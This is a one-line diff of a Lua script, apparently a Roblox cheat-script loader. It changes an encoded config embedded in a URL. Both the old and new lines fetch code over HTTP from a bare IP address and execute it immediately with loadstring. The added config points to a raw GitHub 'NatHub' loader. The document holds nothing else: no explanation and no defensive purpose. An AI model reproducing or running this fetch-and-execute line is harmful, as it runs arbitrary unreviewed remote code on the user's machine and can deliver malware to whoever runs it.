@@ -1,1 +1,1 @@
-loadstring(game:HttpGet("http://109.71.240.235:3910/api/run/eyJpZCI6IjY5OTQwZTBkLTUwMTMtNDQ2Ni1iNTc5LWE5YjY4NTIzZjE5MCIsImtpbmQiOiJsb2FkZXIiLCJ2aXN1YWwiOnsiaWQiOiJ1bml2ZXJzYWwifX0"))()
+loadstring(game:HttpGet("http://109.71.240.235:3910/api/run/eyJpZCI6IjY5OTQwZTBkLTUwMTMtNDQ2Ni1iNTc5LWE5YjY4NTIzZjE5MCIsImtpbmQiOiJsb2FkZXIiLCJ2aXN1YWwiOnsiaWQiOiJjdXN0b20iLCJ1cmwiOiJodHRwczovL3Jhdy5naXRodWJ1c2VyY29udGVudC5jb20vZHkxem40dC9OYXRIdWIvcmVmcy9oZWFkcy9tYWluL2xvYWRlciJ9fQ"))()
